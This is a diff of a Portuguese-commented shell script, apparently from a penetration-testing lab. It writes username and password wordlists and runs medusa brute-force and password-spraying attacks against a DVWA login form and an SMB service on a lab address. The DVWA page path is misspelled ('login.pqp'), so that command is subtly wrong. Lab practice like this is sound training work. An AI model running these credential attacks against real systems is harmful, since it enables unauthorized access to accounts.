@@ -9,3 +9,8 @@ echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
 
 # brute force do site DVWA
 medusa -h 10.0.0.218 -U users.txt -P pass.txt -M http \ -m PAGE:'/dvwa/login.pqp' \ -m FORM:'username=^USER^&password=^pass^&Login=Login' \ -m 'FAIL=Login failed' -t 6
+
+# criação das wordlists e tentativa de acesso com smb
+echo -e "users\nmsfadmin\nadmin\nroot" > users.txt
+echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
+medusa -h 10.0.0.218 -U users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
